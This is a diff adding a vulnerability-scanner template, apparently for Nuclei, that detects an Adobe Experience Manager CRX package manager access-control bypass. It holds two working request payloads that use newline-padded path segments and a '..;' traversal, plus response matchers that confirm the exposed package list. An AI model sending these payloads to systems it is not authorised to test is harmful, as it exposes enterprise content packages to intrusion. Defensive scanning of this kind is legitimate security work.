@@ -1,0 +1,53 @@
+id: jaeles-aem-crx-list-packages
+name: AEM CRX List All Packages
+severity: high
+tags:
+- common
+- jaeles
+references:
+- https://labs.detectify.com/2021/06/28/aem-crx-bypass-0day-control-over-some-enterprise-aem-crx-package-manager/
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - /crx/packmgr/list.jsp;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0aa.css?_dc=1615863080856&_charset_=utf-8&includeVersions=true
+  headers:
+    User-Agent: curl/123
+    Referer: '{{BaseURL}}'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - (contains(header, "buildCount") || contains(body, "buildCount"))
+  - type: word
+    words:
+    - downloadName
+  - type: word
+    words:
+    - acHandling
+- method: GET
+  path:
+  - /content/..;/crx/packmgr/list.jsp;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0a;%0aa.css?_dc=1615863080856&_charset_=utf-8&includeVersions=true
+  headers:
+    User-Agent: curl/123
+    Referer: '{{BaseURL}}'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - (contains(header, "buildCount") || contains(body, "buildCount"))
+  - type: word
+    words:
+    - downloadName
+  - type: word
+    words:
+    - acHandling
